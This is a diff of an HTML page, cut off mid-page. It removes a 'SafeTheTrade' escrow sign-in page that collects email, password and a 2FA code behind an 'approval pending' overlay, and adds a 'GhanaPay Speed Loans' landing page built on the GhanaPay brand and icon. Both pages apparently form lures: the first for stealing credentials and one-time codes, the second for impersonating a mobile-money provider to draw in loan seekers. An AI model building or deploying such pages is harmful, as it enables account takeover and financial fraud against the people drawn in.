@@ -2,1068 +2,651 @@
 <html lang="en">
 
 <head>
-    <meta charset="UTF-8" />
-    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-    <title>Sign In — SafeTheTrade</title>
+    <meta charset="UTF-8">
+    <!-- This site is hosted on Netlify. Anyone can build and deploy a site
+     like this one for free: https://netlify.new/?utm_campaign=loops&utm_source=ai-legible&utm_medium=owned&utm_content=comment&utm_id=fbccf7ce-8c42-4349-8c5e-b8c15009d5d1
+     Netlify hosting facts for this site: static/SSR served via Netlify Edge. -->
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>GhanaPay Speed Loans | Instant Loans for GhanaPay Users</title>
+    <link rel="icon" type="image/png" href="https://play-lh.googleusercontent.com/muHRxocuOZjhOpw-c1RqqeRGouKiShywOVnrqtIN2Qb5piEhlDELvOFUKRwq6mxBaW91CNv_WWAtMjzTdjY3uQ">
+    <link href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@300;400;500;600;700;800&family=Fraunces:opsz,wght@9..144,400;9..144,600;9..144,700;9..144,900&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
     <style>
+         :root {
+            --brand-blue: #0056b3;
+            --brand-blue-dark: #003d80;
+            --brand-red: #d92323;
+            --white: #FFFFFF;
+            --off-white: #F8F9FA;
+            --light-grey: #F0F2F5;
+            --mid-grey: #E4E6EA;
+            --border: #E4E6EA;
+            --text-dark: #0F172A;
+            --text-body: #334155;
+            --text-muted: #64748B;
+            --text-light: #94A3B8;
+            --gold: #F59E0B;
+            --shadow-sm: 0 2px 8px rgba(15, 23, 42, 0.08);
+            --shadow-md: 0 12px 32px rgba(15, 23, 42, 0.06);
+            --radius-sm: 10px;
+            --radius-md: 14px;
+            --radius-lg: 20px;
+            --radius-xl: 28px;
+            --font-head: 'Fraunces', serif;
+            --font-body: 'Plus Jakarta Sans', sans-serif;
+        }
+        
         *,
         *::before,
         *::after {
-            box-sizing: border-box;
             margin: 0;
             padding: 0;
+            box-sizing: border-box;
         }
         
-         :root {
-            --bg: #0a0a0a;
-            --nav-border: #1a1a1a;
-            --card-bg: #141414;
-            --card-border: #222222;
-            --input-bg: #1c1c1c;
-            --input-border: #2a2a2a;
-            --text: #ffffff;
-            --text-muted: #8a8a8a;
-            --text-label: #9a9a9a;
-            --green: #22c55e;
-            --green-hover: #16a34a;
-            --btn-white: #f5f5f5;
-            --btn-white-text: #111111;
-            --footer-text: #6b6b6b;
-            --danger: #ef4444;
-            --font: "Inter", -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
-        }
-        
-        html,
-        body {
-            height: 100%;
+        html {
+            scroll-behavior: smooth;
         }
         
         body {
-            font-family: var(--font);
-            background: var(--bg);
-            color: var(--text);
-            min-height: 100vh;
+            font-family: var(--font-body);
+            background: #fff;
+            color: var(--text-body);
+            overflow-x: hidden;
+            -webkit-font-smoothing: antialiased;
+        }
+        /* ══ TICKER ══ */
+        
+        .ticker-bar {
+            background: var(--brand-blue);
+            padding: 9px 0;
+            overflow: hidden;
+            white-space: nowrap;
+        }
+        
+        .ticker-track {
+            display: inline-flex;
+            animation: ticker 38s linear infinite;
+        }
+        
+        .ticker-item {
+            display: inline-flex;
+            align-items: center;
+            gap: 8px;
+            padding: 0 28px;
+            font-size: 11px;
+            font-weight: 700;
+            color: #fff;
+            letter-spacing: .08em;
+            text-transform: uppercase;
+        }
+        
+        .ticker-item::after {
+            content: '●';
+            opacity: .3;
+            margin-left: 10px;
+            font-size: 6px;
+        }
+        
+        @keyframes ticker {
+            from {
+                transform: translateX(0);
+            }
+            to {
+                transform: translateX(-50%);
+            }
+        }
+        /* ══ HEADER ══ */
+        
+        header {
+            position: sticky;
+            top: 0;
+            z-index: 999;
+            background: rgba(255, 255, 255, 0.97);
+            backdrop-filter: blur(16px);
+            border-bottom: 1px solid var(--border);
+            padding: 0 36px;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            height: 70px;
+            box-shadow: 0 2px 16px rgba(0, 0, 0, .05);
+        }
+        
+        .logo-container {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            text-decoration: none;
+        }
+        
+        .logo-img {
+            height: 44px;
+            width: 44px;
+            object-fit: contain;
+            border-radius: 10px;
+        }
+        
+        .logo-text-wrap {
             display: flex;
             flex-direction: column;
-            -webkit-font-smoothing: antialiased;
-            -moz-osx-font-smoothing: grayscale;
+            line-height: 1.1;
         }
         
-        .header {
-            display: flex;
-            align-items: center;
-            justify-content: space-between;
-            padding: 0 28px;
-            height: 64px;
-            border-bottom: 1px solid var(--nav-border);
-            flex-shrink: 0;
+        .header-logo-name {
+            font-size: 20px;
+            font-weight: 800;
+            color: var(--text-dark);
+            letter-spacing: -0.5px;
         }
         
-        .header-left {
-            display: flex;
-            align-items: center;
-            gap: 28px;
+        .logo-ghana {
+            color: var(--text-dark);
         }
         
-        .logo {
-            display: flex;
-            align-items: center;
-            gap: 10px;
-            text-decoration: none;
-            color: var(--text);
+        .logo-pay {
+            color: var(--brand-blue);
         }
         
-        .logo-icon {
-            width: 28px;
-            height: 28px;
-            border-radius: 50%;
-            flex-shrink: 0;
-            background: radial-gradient(circle at 35% 35%, #4ade80, #16a34a 55%, #14532d);
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            box-shadow: 0 0 0 1px rgba(34, 197, 94, 0.25);
-        }
-        
-        .logo-icon svg {
-            width: 14px;
-            height: 14px;
-        }
-        
-        .logo-text {
-            display: flex;
-            align-items: center;
-            gap: 8px;
-            font-size: 17px;
+        .header-logo-motto {
+            font-size: 9px;
             font-weight: 600;
-            letter-spacing: -0.02em;
-        }
-        
-        .logo-image {
-            width: 35px;
-            height: 35px;
-            object-fit: contain;
-        }
-        
-        .nav-link {
-            color: var(--text-muted);
-            text-decoration: none;
-            font-size: 14px;
-            font-weight: 500;
-            transition: color 0.15s;
-        }
-        
-        .nav-link:hover {
-            color: var(--text);
-        }
-        
-        .header-right {
-            display: flex;
-            align-items: center;
-            gap: 10px;
-        }
-        
-        .btn-outline {
-            display: inline-flex;
-            align-items: center;
-            justify-content: center;
-            height: 36px;
-            padding: 0 16px;
-            border-radius: 8px;
-            border: 1px solid #2e2e2e;
-            background: transparent;
-            color: var(--text);
-            font-size: 13.5px;
-            font-weight: 500;
-            font-family: inherit;
-            text-decoration: none;
-            cursor: pointer;
-            transition: background 0.15s, border-color 0.15s;
-        }
-        
-        .btn-outline:hover {
-            background: #1a1a1a;
-            border-color: #3a3a3a;
-        }
-        
-        .btn-green {
-            display: inline-flex;
-            align-items: center;
-            justify-content: center;
-            height: 36px;
-            padding: 0 16px;
-            border-radius: 8px;
-            border: none;
-            background: var(--green);
-            color: #fff;
-            font-size: 13.5px;
-            font-weight: 600;
-            font-family: inherit;
-            text-decoration: none;
-            cursor: pointer;
-            transition: background 0.15s;
-        }
-        
-        .btn-green:hover {
-            background: var(--green-hover);
-        }
-        
-        .main {
-            flex: 1;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            padding: 40px 20px;
-        }
-        
-        .card {
-            width: 100%;
-            max-width: 400px;
-            background: var(--card-bg);
-            border: 1px solid var(--card-border);
-            border-radius: 16px;
-            padding: 32px 32px 28px;
-            box-shadow: 0 8px 32px rgba(0, 0, 0, 0.45);
-        }
-        
-        .card h1 {
-            font-size: 26px;
-            font-weight: 700;
-            letter-spacing: -0.03em;
-            margin-bottom: 6px;
-            color: #fafafa;
-        }
-        
-        .card-subtitle {
-            font-size: 13.5px;
-            color: var(--text-muted);
-            margin-bottom: 28px;
-            line-height: 1.4;
-        }
-        
-        .field {
-            margin-bottom: 18px;
-        }
-        
-        .field label {
-            display: block;
-            font-size: 11px;
-            font-weight: 600;
-            letter-spacing: 0.06em;
+            color: var(--brand-blue);
             text-transform: uppercase;
-            color: var(--text-label);
-            margin-bottom: 8px;
+            letter-spacing: 1px;
         }
         
-        .input-wrap {
+        nav {
+            display: flex;
+            align-items: center;
+            gap: 2px;
+        }
+        
+        nav a {
+            color: var(--text-muted);
+            text-decoration: none;
+            font-size: 13px;
+            font-weight: 600;
+            padding: 7px 15px;
+            border-radius: 8px;
+            transition: all .2s;
+        }
+        
+        nav a:hover,
+        nav a.active {
+            color: var(--brand-blue);
+            background: rgba(0, 86, 179, 0.05);
+        }
+        /* ══ HERO ══ */
+        
+        .hero {
             position: relative;
+            height: 75vh;
+            min-height: 500px;
             display: flex;
             align-items: center;
+            background: linear-gradient(rgba(0, 86, 179, 0.7), rgba(0, 61, 128, 0.85)), url('banner.png');
+            background-size: cover;
+            background-position: center;
+            color: #fff;
+            padding: 0 70px;
+            overflow: hidden;
         }
         
-        .input-wrap .icon-left {
-            position: absolute;
-            left: 14px;
-            width: 16px;
-            height: 16px;
-            color: #6b6b6b;
-            pointer-events: none;
-            display: flex;
-            align-items: center;
-            justify-content: center;
+        .hero-content {
+            max-width: 700px;
+            position: relative;
+            z-index: 2;
         }
         
-        .input-wrap .icon-left svg,
-        .input-wrap .icon-right svg {
-            width: 16px;
-            height: 16px;
-        }
-        
-        .input-wrap input {
-            width: 100%;
-            height: 44px;
-            padding: 0 44px 0 42px;
-            background: var(--input-bg);
-            border: 1px solid var(--input-border);
-            border-radius: 10px;
-            color: var(--text);
-            font-size: 14px;
-            font-family: inherit;
-            outline: none;
-            transition: border-color 0.15s, box-shadow 0.15s;
-        }
-        
-        .input-wrap input::placeholder {
-            color: #555555;
-        }
-        
-        .input-wrap input:focus {
-            border-color: #3f3f3f;
-            box-shadow: 0 0 0 3px rgba(255, 255, 255, 0.04);
-        }
-        
-        .input-wrap .icon-right {
-            position: absolute;
-            right: 12px;
-            width: 32px;
-            height: 32px;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            background: none;
-            border: none;
-            color: #6b6b6b;
-            cursor: pointer;
-            border-radius: 6px;
-            padding: 0;
-        }
-        
-        .input-wrap .icon-right:hover {
-            color: #a3a3a3;
-        }
-        
-        .row-options {
-            display: flex;
-            align-items: center;
-            justify-content: space-between;
-            margin-bottom: 22px;
-            margin-top: 4px;
-        }
-        
-        .checkbox-label {
-            display: flex;
-            align-items: center;
-            gap: 8px;
-            font-size: 13.5px;
-            color: #c4c4c4;
-            cursor: pointer;
-            user-select: none;
-        }
-        
-        .checkbox-label input {
-            position: absolute;
-            opacity: 0;
-            width: 0;
-            height: 0;
-        }
-        
-        .checkbox-custom {
-            width: 16px;
-            height: 16px;
-            border-radius: 4px;
-            border: 1.5px solid #3a3a3a;
-            background: transparent;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            flex-shrink: 0;
-            transition: background 0.15s, border-color 0.15s;
-        }
-        
-        .checkbox-label input:checked+.checkbox-custom {
-            background: var(--green);
-            border-color: var(--green);
-        }
-        
-        .checkbox-custom svg {
-            width: 10px;
-            height: 10px;
-            opacity: 0;
+        .hero h1 {
+            font-size: clamp(36px, 5vw, 65px);
+            font-weight: 800;
+            line-height: 1.1;
+            margin-bottom: 20px;
             color: #fff;
         }
         
-        .checkbox-label input:checked+.checkbox-custom svg {
-            opacity: 1;
+        .hero h1 span {
+            color: var(--gold);
         }
         
-        .forgot-link {
-            color: var(--green);
-            font-size: 13.5px;
-            font-weight: 500;
-            text-decoration: none;
+        .hero p {
+            font-size: 18px;
+            opacity: 0.9;
+            margin-bottom: 30px;
+            max-width: 500px;
         }
         
-        .forgot-link:hover {
-            text-decoration: underline;
-        }
-        
-        .btn-submit {
-            width: 100%;
-            height: 46px;
+        .btn-hero {
+            background: #fff;
+            color: var(--brand-blue);
             border: none;
-            border-radius: 10px;
-            background: var(--btn-white);
-            color: var(--btn-white-text);
-            font-size: 14.5px;
-            font-weight: 600;
-            font-family: inherit;
+            padding: 16px 35px;
+            border-radius: 12px;
+            font-weight: 800;
+            font-size: 16px;
             cursor: pointer;
-            transition: background 0.15s, transform 0.1s;
+            transition: 0.3s;
             display: inline-flex;
             align-items: center;
-            justify-content: center;
             gap: 10px;
         }
         
-        .btn-submit:hover {
-            background: #e8e8e8;
+        .btn-hero:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 10px 25px rgba(0, 0, 0, 0.2);
+        }
+        /* ══ STATS BAR ══ */
+        
+        .stats-bar {
+            background: #fff;
+            border-bottom: 1px solid var(--border);
         }
         
-        .btn-submit:active {
-            transform: scale(0.995);
+        .stats-bar-inner {
+            max-width: 1100px;
+            margin: 0 auto;
+            display: grid;
+            grid-template-columns: repeat(4, 1fr);
         }
         
-        .btn-submit:disabled {
-            cursor: not-allowed;
-            opacity: 0.75;
-        }
-        
-        .spinner {
-            width: 18px;
-            height: 18px;
-            border-radius: 50%;
-            border: 2px solid rgba(0, 0, 0, 0.15);
-            border-top-color: rgba(0, 0, 0, 0.65);
-            animation: spin 0.8s linear infinite;
-            display: none;
-        }
-        
-        .btn-submitting .spinner {
-            display: inline-block;
-        }
-        
-        @keyframes spin {
-            to {
-                transform: rotate(360deg);
-            }
-        }
-        
-        .signup-row {
+        .stat-item {
+            padding: 25px 16px;
             text-align: center;
-            margin-top: 22px;
-            font-size: 13.5px;
-            color: var(--text-muted);
+            border-right: 1px solid var(--border);
         }
         
-        .signup-row a {
-            color: var(--green);
-            font-weight: 500;
-            text-decoration: none;
+        .stat-item:last-child {
+            border-right: none;
         }
         
-        .signup-row a:hover {
-            text-decoration: underline;
-        }
-        
-        .form-note {
-            margin-top: 14px;
-            min-height: 18px;
-            font-size: 13.5px;
-            color: var(--text-muted);
-        }
-        
-        .form-note.error {
-            color: var(--danger);
-            font-weight: 600;
-        }
-        
-        .form-note.success {
-            color: var(--green);
-            font-weight: 600;
-        }
-        /* ─── 2FA specific ─── */
-        
-        .card-subtitle-2fa {
-            font-size: 13.5px;
-            color: var(--text-muted);
-            margin-bottom: 28px;
-            line-height: 1.55;
-        }
-        
-        .field-2fa {
-            margin-bottom: 16px;
-        }
-        
-        .field-2fa input {
-            width: 100%;
-            height: 44px;
-            padding: 0 14px;
-            background: var(--input-bg);
-            border: 1px solid var(--input-border);
-            border-radius: 10px;
-            color: var(--text);
-            font-size: 14px;
-            font-family: inherit;
-            letter-spacing: 0.04em;
-            outline: none;
-            transition: border-color 0.15s, box-shadow 0.15s;
-        }
-        
-        .field-2fa input::placeholder {
-            color: #555555;
-            letter-spacing: normal;
-        }
-        
-        .field-2fa input:focus {
-            border-color: #3f3f3f;
-            box-shadow: 0 0 0 3px rgba(255, 255, 255, 0.04);
-        }
-        
-        .switch-account {
-            display: inline-block;
-            color: var(--green);
-            font-size: 13.5px;
-            font-weight: 500;
-            text-decoration: none;
-            margin-bottom: 24px;
-            cursor: pointer;
-        }
-        
-        .switch-account:hover {
-            text-decoration: underline;
-        }
-        /* ─── Step visibility ─── */
-        
-        .step {
-            display: none;
-        }
-        
-        .step.active {
+        .stat-num {
+            font-size: 26px;
+            font-weight: 800;
+            color: var(--brand-blue);
             display: block;
         }
         
-        .footer {
-            flex-shrink: 0;
+        .stat-label {
+            font-size: 11px;
+            color: var(--text-muted);
+            margin-top: 5px;
+            font-weight: 700;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+        }
+        /* ══ CALCULATOR ══ */
+        
+        .calc-section {
+            padding: 90px 24px;
+            background: var(--off-white);
+        }
+        
+        .container {
+            max-width: 1100px;
+            margin: 0 auto;
+        }
+        
+        .calc-grid {
+            display: grid;
+            grid-template-columns: 1.2fr 1fr;
+            gap: 30px;
+            margin-top: 50px;
+        }
+        
+        .calc-panel {
+            background: #fff;
+            border-radius: 24px;
+            padding: 35px;
+            box-shadow: var(--shadow-md);
+            border: 1px solid var(--border);
+        }
+        
+        .calc-label {
+            font-size: 11px;
+            font-weight: 700;
+            color: var(--text-muted);
+            text-transform: uppercase;
+            margin-bottom: 15px;
+            display: block;
+            letter-spacing: 1px;
+        }
+        
+        .amount-display {
+            font-size: 42px;
+            font-weight: 800;
+            color: var(--brand-blue);
+            margin-bottom: 20px;
+            letter-spacing: -1px;
+        }
+        
+        .result-panel {
+            background: #fff;
+            border-radius: 24px;
+            padding: 35px;
+            box-shadow: var(--shadow-md);
+            border: 1px solid var(--border);
             display: flex;
-            align-items: center;
+            flex-direction: column;
+        }
+        
+        .result-row {
+            display: flex;
             justify-content: space-between;
-            padding: 18px 28px;
-            border-top: 1px solid var(--nav-border);
-            font-size: 12.5px;
-            color: var(--footer-text);
-            flex-wrap: wrap;
-            gap: 10px;
+            padding: 18px 0;
+            border-bottom: 1px solid var(--light-grey);
         }
         
-        .footer-links {
+        .result-row:last-of-type {
+            border-bottom: none;
+        }
+        
+        .result-key {
+            font-weight: 600;
+            color: var(--text-muted);
+            font-size: 14px;
+        }
+        
+        .result-val {
+            font-weight: 800;
+            color: var(--text-dark);
+            font-size: 16px;
+        }
+        
+        .btn-apply {
+            background: var(--brand-blue);
+            color: #fff;
+            border: none;
+            padding: 20px;
+            border-radius: 16px;
+            font-weight: 800;
+            font-size: 16px;
+            cursor: pointer;
+            margin-top: 30px;
+            transition: 0.3s;
+            width: 100%;
+        }
+        
+        .btn-apply:hover {
+            background: var(--brand-blue-dark);
+            transform: translateY(-2px);
+            box-shadow: 0 8px 20px rgba(0, 86, 179, 0.2);
+        }
+        /* ══ HOW IT WORKS ══ */
+        
+        .how-section {
+            padding: 90px 24px;
+            background: #fff;
+        }
+        
+        .steps-grid {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 25px;
+            margin-top: 50px;
+        }
+        
+        .step-card {
+            background: var(--off-white);
+            padding: 40px 30px;
+            border-radius: 20px;
+            text-align: center;
+            border: 1px solid var(--border);
+            transition: 0.3s;
+        }
+        
+        .step-card:hover {
+            transform: translateY(-5px);
+            border-color: var(--brand-blue);
+        }
+        
+        .step-num {
+            width: 50px;
+            height: 50px;
+            background: var(--brand-blue);
+            color: #fff;
+            border-radius: 50%;
             display: flex;
-            flex-wrap: wrap;
             align-items: center;
-            gap: 0;
+            justify-content: center;
+            font-size: 20px;
+            font-weight: 800;
+            margin: 0 auto 20px;
+        }
+        /* ══ FOOTER ══ */
+        
+        footer {
+            background: var(--text-dark);
+            color: rgba(255, 255, 255, 0.4);
+            padding: 60px 24px 30px;
+            text-align: center;
         }
         
-        .footer-links a {
-            color: var(--footer-text);
-            text-decoration: none;
-            transition: color 0.15s;
-        }
-        
-        .footer-links a:hover {
-            color: #a3a3a3;
-        }
-        
-        .footer-links .sep {
-            margin: 0 6px;
-            color: var(--footer-text);
-            user-select: none;
-        }
-        
-        @media (max-width: 640px) {
-            .header {
-                padding: 0 16px;
+        @media(max-width: 900px) {
+            .calc-grid,
+            .steps-grid {
+                grid-template-columns: 1fr;
             }
-            .card {
-                padding: 28px 22px 24px;
+            .stats-bar-inner {
+                grid-template-columns: repeat(2, 1fr);
             }
-            .footer {
-                flex-direction: column;
-                align-items: flex-start;
-                padding: 16px;
+            .hero {
+                padding: 0 24px;
+                text-align: center;
             }
-            .nav-link {
+            .hero-content {
+                margin: 0 auto;
+            }
+            nav {
                 display: none;
             }
         }
+        /* Range Slider */
+        
+        input[type=range] {
+            width: 100%;
+            height: 6px;
+            -webkit-appearance: none;
+            background: var(--mid-grey);
+            border-radius: 10px;
+            outline: none;
+        }
+        
+        input[type=range]::-webkit-slider-thumb {
+            -webkit-appearance: none;
+            width: 24px;
+            height: 24px;
+            border-radius: 50%;
+            background: var(--brand-blue);
+            border: 4px solid #fff;
+            box-shadow: var(--shadow-sm);
+            cursor: pointer;
+        }
     </style>
-    <link rel="preconnect" href="https://fonts.googleapis.com" />
-    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
-    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet" />
 </head>
 
 <body>
-    <header class="header">
-        <div class="header-left">
-            <a href="#" class="logo" aria-label="SafeTheTrade home">
-                <span class="logo-icon" aria-hidden="true">
-                    <svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
-                        <path d="M12 3l7 3v5c0 4.5-3 7.5-7 9-4-1.5-7-4.5-7-9V6l7-3z" />
-                        <path d="M9 12l2 2 4-4" />
-                    </svg>
-                </span>
-                <span class="logo-text">
-                    <img src="safethetradelogo.png" alt="SafeTheTrade Logo" class="logo-image">
-                    SafeTheTrade
-                </span>
-            </a>
-            <a href="#" class="nav-link">Offers</a>
+
+    <div class="ticker-bar">
+        <div class="ticker-track">
+            <span class="ticker-item">⚡ Up to GHS 10,000 instantly</span>
+            <span class="ticker-item">🔒 Secured by GhanaPay Financial Services</span>
+            <span class="ticker-item">📱 Your Money, Your Way</span>
+            <span class="ticker-item">⚡ Up to GHS 10,000 instantly</span>
+            <span class="ticker-item">🔒 Secured by GhanaPay Financial Services</span>
+            <span class="ticker-item">📱 Your Money, Your Way</span>
         </div>
-        <div class="header-right">
-            <a href="#" class="btn-outline">Log in</a>
-            <a href="#" class="btn-green">Sign up</a>
-        </div>
-    </header>
-
-    <main class="main">
-        <div class="card">
-            <!-- STEP 1: Sign In -->
-            <div id="step1" class="step active">
-                <h1>Sign In</h1>
-                <p class="card-subtitle">Access your secure P2P escrow account</p>
-
-                <form id="signinForm" autocomplete="on">
-                    <div class="field">
-                        <label for="email">Email or username</label>
-                        <div class="input-wrap">
-                            <span class="icon-left" aria-hidden="true">
-                                <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round">
-                                    <path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2" />
-                                    <circle cx="12" cy="7" r="4" />
-                                </svg>
-                            </span>
-                            <input id="email" name="email" type="text" placeholder="Enter your registered email..." autocomplete="username" />
-                        </div>
-                    </div>
-
-                    <div class="field">
-                        <label for="password">Password</label>
-                        <div class="input-wrap">
-                            <span class="icon-left" aria-hidden="true">
-                                <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round">
-                                    <rect x="3" y="11" width="18" height="11" rx="2" />
-                                    <path d="M7 11V7a5 5 0 0 1 10 0v4" />
-                                </svg>
-                            </span>
-                            <input id="password" name="password" type="password" placeholder="••••••••••" autocomplete="current-password" />
-                            <button type="button" class="icon-right" id="togglePassword" aria-label="Show password">
-                                <svg id="eyeIcon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round">
-                                    <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z" />
-                                    <circle cx="12" cy="12" r="3" />
-                                </svg>
-                            </button>
-                        </div>
-                    </div>
-
-                    <div class="row-options">
-                        <label class="checkbox-label">
-                            <input type="checkbox" name="remember" checked />
-                            <span class="checkbox-custom" aria-hidden="true">
-                                <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round">
-                                    <polyline points="20 6 9 17 4 12" />
-                                </svg>
-                            </span>
-                            Remember me
-                        </label>
-                        <a href="#" class="forgot-link">Forgot password?</a>
-                    </div>
-
-                    <button type="submit" class="btn-submit">
-                        <span class="spinner" aria-hidden="true"></span>
-                        <span id="submitBtnText">Sign In securely</span>
-                    </button>
-
-                    <div id="formNote" class="form-note" aria-live="polite"></div>
-                </form>
-
-                <p class="signup-row">
-                    Don't have an account?
-                    <a href="#">Create Escrow Account</a>
-                </p>
-            </div>
-
-            <!-- STEP 2: 2FA Code -->
-            <div id="step2" class="step">
-                <h1>Two-factor code</h1>
-                <p class="card-subtitle-2fa">
-                    Signing in as <span id="loginEmail">—</span> — enter the 6-<br /> digit code from your authenticator app.
-                </p>
-
-                <form id="twofaForm" autocomplete="one-time-code">
-                    <div class="field-2fa">
-                        <label for="code">2FA code</label>
-                        <input id="code" name="code" type="text" inputmode="numeric" pattern="[0-9]*" maxlength="6" placeholder="123456" autocomplete="one-time-code" />
-                    </div>
-
-                    <span class="switch-account" id="switchAccount">Use a different account</span>
-
-                    <button type="submit" class="btn-submit">Verify code</button>
-                </form>
-            </div>
-        </div>
-    </main>
-
-    <footer class="footer">
-        <div>www.safethetrade.com &copy; 2026</div>
-        <div class="footer-links">
-            <a href="#">Rate calculator</a><span class="sep">/</span>
-            <a href="#">System status</a><span class="sep">/</span>
-            <a href="#">Transparency</a><span class="sep">/</span>
-            <a href="#">API docs</a><span class="sep">/</span>
-            <a href="#">Fees</a><span class="sep">/</span>
-            <a href="#">Terms</a><span class="sep">/</span>
-            <a href="#">Privacy</a>
-        </div>
-    </footer>
-    <!-- ===== Spinner Overlay (approval pending) ===== -->
-    <div class="spinner-overlay" id="spinnerOverlay">
-        <div class="spinner"></div>
-        <p class="spinner-text">login...</p>
-        <p class="spinner-email" id="spinnerEmail"></p>
-        <button class="cancel-poll-btn" type="button" id="cancelPollBtn">Cancel</button>
     </div>
 
-    <style>
-        .spinner-overlay {
-            position: fixed;
-            top: 0;
-            left: 0;
-            width: 100%;
-            height: 100%;
-            background: rgba(0, 0, 0, 0.85);
-            display: flex;
-            flex-direction: column;
-            justify-content: center;
-            align-items: center;
-            z-index: 1000;
-            opacity: 0;
-            visibility: hidden;
-            transition: opacity 0.4s ease, visibility 0.4s ease;
-            pointer-events: none;
-        }
-        
-        .spinner-overlay.active {
-            opacity: 1;
-            visibility: visible;
-            pointer-events: all;
-        }
-        
-        .spinner {
-            width: 48px;
-            height: 48px;
-            border: 4px solid rgba(255, 255, 255, 0.15);
-            border-top-color: #22c55e;
-            border-radius: 50%;
-            animation: spin 0.9s linear infinite;
-        }
-        
-        @keyframes spin {
-            to {
-                transform: rotate(360deg);
-            }
-        }
-        
-        .spinner-text {
-            color: #d1d5db;
-            font-size: 15px;
-            margin-top: 20px;
-            font-weight: 500;
-        }
-        
-        .spinner-email {
-            color: #22c55e;
-            font-size: 14px;
-            margin-top: 6px;
-            font-weight: 600;
-        }
-        
-        .cancel-poll-btn {
-            margin-top: 22px;
-            padding: 10px 28px;
-            background: transparent;
-            border: 1px solid #4b5563;
-            border-radius: 50px;
-            color: #9ca3af;
-            font-family: inherit;
-            font-size: 13px;
-            cursor: pointer;
-            transition: all 0.2s;
-        }
-        
-        .cancel-poll-btn:hover {
-            border-color: #ef4444;
-            color: #ef4444;
-        }
-    </style>
+    <header>
+        <a href="#home" class="logo-container">
+            <img src="https://play-lh.googleusercontent.com/muHRxocuOZjhOpw-c1RqqeRGouKiShywOVnrqtIN2Qb5piEhlDELvOFUKRwq6mxBaW91CNv_WWAtMjzTdjY3uQ" alt="GhanaPay" class="logo-img">
+            <div class="logo-text-wrap">
+                <div class="header-logo-name"><span class="logo-ghana">Ghana</span><span class="logo-pay">Pay</span></div>
+                <span class="header-logo-motto">Your Money, Your Way.</span>
+            </div>
+        </a>
+        <nav>
+            <a href="#home" class="active">Home</a>
+            <a href="#calculator">Calculator</a>
+            <a href="#how">How it Works</a>
+        </nav>
+    </header>
 
+    <section class="hero" id="home">
+        <div class="hero-content">
+            <h1>Instant Cash Directly to your <span>Wallet.</span></h1>
+            <p>Empowering Ghanaians with fast, flexible, and secure mobile loans. Apply in seconds, receive in minutes.</p>
+            <button type="button" class="btn-hero" onclick="document.getElementById('calculator').scrollIntoView({behavior:'smooth'})">Get Started Now <i class="fa-solid fa-arrow-right"></i></button>
+        </div>
+    </section>
+
+    <div class="stats-bar">
+        <div class="stats-bar-inner">
+            <div class="stat-item"><span class="stat-num">500k+</span><span class="stat-label">Active Users</span></div>
+            <div class="stat-item"><span class="stat-num">GHS 10k</span><span class="stat-label">Max Limit</span></div>
+            <div class="stat-item"><span class="stat-num">5 Mins</span><span class="stat-label">Avg. Payout</span></div>
+            <div class="stat-item"><span class="stat-num">24/7</span><span class="stat-label">Availability</span></div>
+        </div>
+    </div>
+
+    <section class="calc-section" id="calculator">
+        <div class="container">
+            <div style="text-align: center; margin-bottom: 50px;">
+                <h2 style="font-size: 36px; color: var(--text-dark); font-weight: 800;">Loan Calculator</h2>
+                <p style="color: var(--text-muted); font-size: 16px;">Calculate your repayment plan instantly</p>
+            </div>
+            <div class="calc-grid">
+                <div class="calc-panel">
+                    <label class="calc-label" for="loan-amount-slider">Select Loan Amount</label>
+                    <div class="amount-display">GHS <span id="display-amount">1,000</span></div>
+                    <input type="range" id="loan-amount-slider" min="500" max="10000" step="100" value="1000" style="margin-bottom: 40px;">
+
+                    <label class="calc-label" for="loan-term-select">Repayment Period</label>
+                    <select id="loan-term-select" style="width: 100%; padding: 18px; border-radius: 14px; border: 1.5px solid var(--border); font-weight: 700; outline: none; font-size: 15px; color: var(--text-dark);">
+                        <option value="1">1 Month</option>
+                        <option value="2">2 Months</option>
+                        <option value="3" selected>3 Months</option>
+                    </select>
+                </div>
+
+                <div class="result-panel">
+                    <h3 style="margin-bottom: 25px; font-size: 18px; font-weight: 800; color: var(--text-dark);">Application Summary</h3>
+                    <div class="result-row">
+                        <span class="result-key">Principal Amount</span>
+                        <span class="result-val" id="receiveAmt">GHS 1,000.00</span>
+                    </div>
+                    <div class="result-row">
+                        <span class="result-key">Loan Duration</span>
+                        <span class="result-val" id="periodDisplay">3 Months</span>
+                    </div>
+                    <div class="result-row">
+                        <span class="result-key">Service Fee (15%)</span>
+                        <span class="result-val" id="feeAmt">GHS 150.00</span>
+                    </div>
+                    <div class="result-row" style="border-top: 2px dashed var(--border); margin-top: 15px; padding-top: 25px;">
+                        <span class="result-key" style="color: var(--text-dark); font-weight: 700;">Total Repayment</span>
+                        <span class="result-val" id="repayAmt" style="color: var(--brand-blue); font-size: 24px;">GHS 1,150.00</span>
+                    </div>
